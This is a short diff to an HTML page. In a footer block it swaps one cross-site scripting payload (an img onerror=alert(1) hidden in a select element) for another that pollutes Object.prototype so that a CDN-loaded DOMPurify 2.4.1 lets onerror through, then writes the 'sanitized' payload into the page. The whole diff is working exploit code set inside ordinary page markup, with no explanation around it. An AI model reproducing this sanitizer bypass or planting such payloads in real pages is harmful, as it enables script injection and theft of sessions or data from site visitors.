@@ -32,7 +32,10 @@ info:
 
 <!-- Footer with your name -->
 <div style="position: fixed; bottom: 10px; right: 10px; font-size: 12px; color: #888;">
-  <select><button><selectedcontent></selectedcontent></button><option selected=javascript:1><img src=x onerror=alert(1)>x</option></select>
+  <script>Object.prototype.hasOwnProperty=Object</script>
+<script>Object.prototype.ALLOWED_ATTR=["src","onerror"]</script>
+<script src=//cdn.jsdelivr.net/npm/dompurify@2.4.1/dist/purify.min.js></script>
+<script>document.write(DOMPurify.sanitize('<img src=x onerror=alert(1)>'))</script>
 </div>
 
 
